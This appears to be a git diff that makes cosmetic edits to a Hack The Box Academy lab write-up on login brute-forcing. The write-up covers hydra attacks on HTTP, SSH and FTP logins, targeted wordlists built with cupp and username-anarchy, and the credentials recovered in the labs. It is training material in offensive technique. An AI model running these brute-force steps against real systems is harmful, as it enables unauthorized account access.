@@ -58,7 +58,7 @@ In this module, we dissect login brute-forcing and password spraying tradecraft 
 
 #### Technical Methodology & Exploit Execution:
 
-lets enter in the browser to the URL:
+let's enter in the browser to the URL:
 `http://<target-IP>:<target-port>`
 
 
@@ -70,7 +70,7 @@ betterdefaultpasslist.txt'.
 And we will use the bruteforce tool 'hydra'.
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/login-brute-forcing/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -89,13 +89,13 @@ attack the website root's path:
 The bruteforce found the credentials 'admin:admin'.
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/login-brute-forcing/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/login-brute-forcing/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/login-brute-forcing/p002_03.jpg)
-*_Figure 2.3 — Lab execution and output verification (Page 2)_*
+*Figure 2.3 — Lab execution and output verification (Page 2)*
 
 
 > **Lab Question (Page 3)**: Try running the same exercise on the question from the previous section, to learn how to brute force for users.
@@ -120,10 +120,10 @@ wget https://github.com/brannondorsey/naive-hashcat/releases/download/data/rocky
 *
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/login-brute-forcing/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/login-brute-forcing/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -138,16 +138,16 @@ username:
 '-f' – stop after the first successful login. *:
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/login-brute-forcing/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/login-brute-forcing/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/login-brute-forcing/p004_03.png)
-*_Figure 4.3 — Lab execution and output verification (Page 4)_*
+*Figure 4.3 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.4 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/login-brute-forcing/p004_04.jpg)
-*_Figure 4.4 — Lab execution and output verification (Page 4)_*
+*Figure 4.4 — Lab execution and output verification (Page 4)*
 
 
 Now for the second brute force – brute force for the username where we have
@@ -158,7 +158,7 @@ admin -u -f `<target-IP>` -s `<target-port>` http-get /
 ```
 
 
-Now when those are done, lets bruteforce for the 'admin' in both username
+Now when those are done, let's bruteforce for the 'admin' in both username
 and password:
 ```bash
 hydra -L /usr/share/seclists/Usernames/Names/names.txt -P
@@ -172,10 +172,10 @@ bruteforcing time. in real case, bruteforcing for the credentials will take much
 much longer. **
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/login-brute-forcing/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/login-brute-forcing/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 ### Login Form Attacks
@@ -189,15 +189,15 @@ much longer. **
 
 proceeding on the obtained login page:
 
-Lets click the 'Click Here to Login':
+Let's click the 'Click Here to Login':
 
-Another login panel, lets enter some bogus credentials to see the http request:
+Another login panel, let's enter some bogus credentials to see the http request:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/login-brute-forcing/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/login-brute-forcing/p006_02.png)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 Now we are dealing with a POST request, with the parameters 'username' and
@@ -218,19 +218,19 @@ The credentials are 'admin:password1'
 We get to this page:
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/login-brute-forcing/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/login-brute-forcing/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 With the flag in the bottom of it.
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/login-brute-forcing/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/login-brute-forcing/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 ### Service Authentication Brute Forcing
@@ -244,7 +244,7 @@ With the flag in the bottom of it.
 
 we will have to create a customized – personalized password wordlist,
 matching 'b.gates' specific details. We will use the tool 'cupp' for this endeavor .
-Lets download it using apt installto the pwnbox:
+Let's download it using apt installto the pwnbox:
 ```bash
 sudo apt install cupp
 ```
@@ -258,13 +258,13 @@ When installed – we start the tool with the command:
 cupp -i
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/login-brute-forcing/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/login-brute-forcing/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/login-brute-forcing/p009_03.jpg)
-*_Figure 9.3 — Lab execution and output verification (Page 9)_*
+*Figure 9.3 — Lab execution and output verification (Page 9)*
 
 
 We are requested to enter all of the information we know
@@ -298,13 +298,13 @@ Now we have the output file william.txt ready, containing all off the passwords.
 However, remembering the password policy from the previous section:
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/login-brute-forcing/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/login-brute-forcing/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/login-brute-forcing/p011_03.jpg)
-*_Figure 11.3 — Lab execution and output verification (Page 11)_*
+*Figure 11.3 — Lab execution and output verification (Page 11)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -317,18 +317,21 @@ hydra -l b.gates -P william.txt -u -f ssh://<target-IP>:<target-port>
 Credentials found! 'b.gates:4dn1l3M!$'
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/login-brute-forcing/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/login-brute-forcing/p012_02.png)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/login-brute-forcing/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-./ssh_bruteforce.sh `<target-IP>` `<target-port>` b.gates
+```bash
+./ssh_bruteforce.sh <target-IP> <target-port> b.gates
+```
+
 william.txt
 
 
@@ -336,16 +339,16 @@ The advantage in this script over the hydra – is that the ssh_bruteforce.sh no
 only finds the password, but automatically connects you to the target server
 using the obtained credentials.
 
-Anyway now that we are in, lets take the flag:
+Anyway now that we are in, let's take the flag:
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/login-brute-forcing/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/login-brute-forcing/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/login-brute-forcing/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 
 > **Lab Question (Page 14)**: Once you ssh in, try brute forcing the FTP login for the other user. You should find another flag in their home directory. What is the flag?
@@ -355,7 +358,7 @@ Anyway now that we are in, lets take the flag:
 
 #### Technical Methodology & Exploit Execution:
 
-in the target machine (on b.gates user) – lets run
+in the target machine (on b.gates user) – let's run
 ```bash
 ls /home
 ```
@@ -364,13 +367,16 @@ to see who else is there:
 There is 'm.gates' user as well.
 
 Now as we can not assured that the FTP service is running on the default port –
-lets confirm it does indeed runs on port 21:
+let's confirm it does indeed runs on port 21:
+
+```bash
 netstat -antp | grep -i list
+```
 
 
 Good it does!
 
-Lets bruteforce the ftp service using 'm.gates' user and the wordlist we saw at
+Let's bruteforce the ftp service using 'm.gates' user and the wordlist we saw at
 'b.gates' home directory – 'rockyou-10.txt':
 ```bash
 hydra -l m.gates -P rockyou-10.txt ftp://127.0.0.1
@@ -380,29 +386,29 @@ hydra -l m.gates -P rockyou-10.txt ftp://127.0.0.1
 Credentials found: 'm.gates:computer'.
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/login-brute-forcing/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/login-brute-forcing/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/login-brute-forcing/p014_03.jpg)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
-Lets login to the ftp service using the obtained credentials:
+Let's login to the ftp service using the obtained credentials:
 ftp 127.0.0.1
 
 
-Lets get the flag from the ftp server to the pwnbox, and take it:
+Let's get the flag from the ftp server to the pwnbox, and take it:
 
 *by doing 'get flag.txt' we overwrite the original flag there was on the target
 machine. but we do not care about that flag anymore. *
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/login-brute-forcing/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/login-brute-forcing/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
 ### Capstone: Skills Assessment
@@ -414,7 +420,7 @@ machine. but we do not care about that flag anymore. *
 
 #### Technical Methodology & Exploit Execution:
 
-lets access the target machine website:
+let's access the target machine website:
 `http://<target-IP>:<target-port>`
 
 
@@ -425,10 +431,10 @@ Taking a look at burpsuite intercepted login request:
 We are dealing with a HTTP GET request.
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/login-brute-forcing/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/login-brute-forcing/p016_02.png)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
 We will use the same dual username:password wordlist we used in the 'Default
@@ -439,13 +445,13 @@ hydra -C /usr/share/seclists/Passwords/Default-Credentials/ftp-betterdefaultpass
 ```
 
 
-The credentials are 'user:password' . Lets login:
+The credentials are 'user:password' . Let's login:
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/login-brute-forcing/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/login-brute-forcing/p017_02.png)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 
 > **Lab Question (Page 18)**: Once you access the login page, you are tasked to brute force your way into this page as well. What is the flag hidden inside?
@@ -455,15 +461,15 @@ The credentials are 'user:password' . Lets login:
 
 #### Technical Methodology & Exploit Execution:
 
-lets proceed with the 'Click Here to Login':
+let's proceed with the 'Click Here to Login':
 
-We get to an admin panel. Lets see a login request in burpsuite:
+We get to an admin panel. Let's see a login request in burpsuite:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/login-brute-forcing/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/login-brute-forcing/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -477,23 +483,23 @@ in'"
 ```
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/login-brute-forcing/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 
 The credentials are 'user:harrypotter'
-Lets login:
+Let's login:
 
 
 And we have the flag! (and some password policies)
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/login-brute-forcing/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/login-brute-forcing/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/login-brute-forcing/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 
 ### Capstone: Skills Assessment
@@ -506,11 +512,11 @@ And we have the flag! (and some password policies)
 #### Technical Methodology & Exploit Execution:
 
 so, the name of the employee from the previous skill assessment
-question is 'Harry Potter' . Lets use 'username-anarchy' tool to generate a
+question is 'Harry Potter' . Let's use 'username-anarchy' tool to generate a
 considerable username wordlist, and then use the tool 'cupp' to generate
 personalized password list.
 
-Lets start with the username generation list.
+Let's start with the username generation list.
 We will clone the tool:
 ```bash
 git clone https://github.com/urbanadventurer/username-anarchy.git
@@ -525,13 +531,13 @@ then generate the wordlist using the command:
 Username list 'hpotter.txt' is ready and contains 15 values.
 
 Now for the password list:
-Lets install 'cupp':
+Let's install 'cupp':
 ```bash
 sudo apt install cupp
 ```
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/login-brute-forcing/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 
 then
@@ -564,27 +570,30 @@ words? Y/[N]:y
 
 
 And off course, we reduce the wordlist based on the password policy:
+
+```bash
 sed -ri '/^.{,7}$/d' harry.txt;
 sed -ri '/[!-/:-@\[-`\{-~]+/!d' harry.txt;
 sed -ri '/[0-9]+/!d' harry.txt;
+```
 
 
 Now we have both the username list 'hpotter.txt' and the password list
-'harry.txt' ready. Lets bruteforce:
+'harry.txt' ready. Let's bruteforce:
 ```bash
 hydra -L hpotter.txt -P harry.txt -u -f ssh://<target-IP>:<target-port>
 ```
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/login-brute-forcing/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/login-brute-forcing/p023_02.jpg)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 
 The credentials are 'harry.potter:H4rry!!!'
 
-Lets ssh connect with the obtained credentials to the target machine:
+Let's ssh connect with the obtained credentials to the target machine:
 ```bash
 ssh harry.potter@<target-IP> -p <target-port>
 ```
@@ -595,19 +604,19 @@ and enter the password
 
 We are in!
 
-Lets take the flag:
+Let's take the flag:
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/login-brute-forcing/p024_01.jpg)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/login-brute-forcing/p024_02.jpg)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/login-brute-forcing/p024_03.jpg)
-*_Figure 24.3 — Lab execution and output verification (Page 24)_*
+*Figure 24.3 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.4 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/login-brute-forcing/p024_04.jpg)
-*_Figure 24.4 — Lab execution and output verification (Page 24)_*
+*Figure 24.4 — Lab execution and output verification (Page 24)*
 
 
 > **Lab Question (Page 25)**: Once you are in, you should find that another user exists in server. Try to brute force their login, and get their flag.
@@ -618,7 +627,7 @@ Lets take the flag:
 #### Technical Methodology & Exploit Execution:
 
 in the target machine (on 'harry.potter' ssh session from previous
-question) – lets run:
+question) – let's run:
 ```bash
 ls /home
 ```
@@ -626,11 +635,14 @@ to see what other users there are on the system:
 
 'g.potter'.
 
-Now lets see what services we can bruteforce:
+Now let's see what services we can bruteforce:
+
+```bash
 netstat -antp | grep -i list
+```
 
 
-There is FTP service running on port 21. Lets bruteforce that (with hydra, which
+There is FTP service running on port 21. Let's bruteforce that (with hydra, which
 also here is pre-installed on the target machine).
 We will use the wordlist 'rockyou-30.txt we saw on the target machine
 'harry.potter's home directory:
@@ -642,26 +654,26 @@ hydra -l g.potter -P rockyou-30.txt ftp://127.0.0.1
 The ftp credentials 'g.potter:harry' were found.
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/login-brute-forcing/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/login-brute-forcing/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.3 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/login-brute-forcing/p025_03.jpg)
-*_Figure 25.3 — Lab execution and output verification (Page 25)_*
+*Figure 25.3 — Lab execution and output verification (Page 25)*
 
 
-Lets login:
+Let's login:
 ftp 127.0.0.1
 
 
-We are in. lets get the flag from the ftp to the target machine and take it:
+We are in. let's get the flag from the ftp to the target machine and take it:
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/login-brute-forcing/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/login-brute-forcing/p026_02.jpg)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 
 ### Login Forms
@@ -673,17 +685,17 @@ We are in. lets get the flag from the ftp to the target machine and take it:
 
 #### Technical Methodology & Exploit Execution:
 
-lets open the login form in the browser:
+let's open the login form in the browser:
 
 
-Lets send some username and password, and intercept the request in
+Let's send some username and password, and intercept the request in
 burpsuite:
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/login-brute-forcing/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/login-brute-forcing/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -694,13 +706,13 @@ hydra -l admin -P rockyou.txt -f <target-IP> -s <target-port> http-post-form
 ```
 
 
-Credentials found! 'admin:zxcvbnm' . Lets login:
+Credentials found! 'admin:zxcvbnm' . Let's login:
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/login-brute-forcing/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/login-brute-forcing/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 
 ### Custom Wordlists
@@ -712,7 +724,7 @@ Credentials found! 'admin:zxcvbnm' . Lets login:
 
 #### Technical Methodology & Exploit Execution:
 
-lets open the login form in the browser:
+let's open the login form in the browser:
 
 
 As instructed by the section's guide – we are targeting 'Jame Smith'.
@@ -720,36 +732,44 @@ We will use 'username-anarchy' to generate designated username list, and
 'cupp' to generate designated password list.
 
 Username anarchy:
-First lets install the tool:
+First let's install the tool:
 ```bash
 sudo apt install ruby -y;
 git clone https://github.com/urbanadventurer/username-
 anarchy.git;
 ```bash
-```
+
+```bash
 cd username-anarchy;
 ```
+
 
 
 *
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/login-brute-forcing/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/login-brute-forcing/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 
 *
 
 
-Now lets create a username list based on 'Jane Smith' name:
-./username-anarchy Jane Smith > jane_smith_usernames.txt;
-The output was saved to 'jane_smith_usernames.txt'.
+Now let's create a username list based on 'Jane Smith' name:
+
+```bash
+./username-anarchy Jane Smith > jane_smith_usernames.txt; The output was saved to 'jane_smith_usernames.txt'.
+```
 
 CUPP:
-Now lets generate the password list, lets download cupp (if not installed):
+Now let's generate the password list, let's download cupp (if not installed):
+
+```bash
 sudo apt install cupp -y
+```
+
 ```
 ```bash
 
@@ -762,16 +782,16 @@ Then we start it:
 cupp -i
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/login-brute-forcing/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/login-brute-forcing/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/login-brute-forcing/p030_03.jpg)
-*_Figure 30.3 — Lab execution and output verification (Page 30)_*
+*Figure 30.3 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.4 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/login-brute-forcing/p030_04.png)
-*_Figure 30.4 — Lab execution and output verification (Page 30)_*
+*Figure 30.4 — Lab execution and output verification (Page 30)*
 
 
 we put the following details:
@@ -809,14 +829,14 @@ At least one lowercase letter
 At least one number
 At least two special characters (from the set !@#$%^&*)
 
-Lets remove every string in the 'jane.txt' worslist does doesn't quality to those
+Let's remove every string in the 'jane.txt' worslist does doesn't quality to those
 requirements:
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/login-brute-forcing/p032_01.jpg)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/login-brute-forcing/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 
 ```bash
@@ -840,13 +860,13 @@ hydra -L jane_smith_usernames.txt -P jane-filtered.txt
 We have a credentials! 'jane:3n4J!!'
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/login-brute-forcing/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/login-brute-forcing/p033_02.jpg)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/login-brute-forcing/p033_03.jpg)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 
 ---
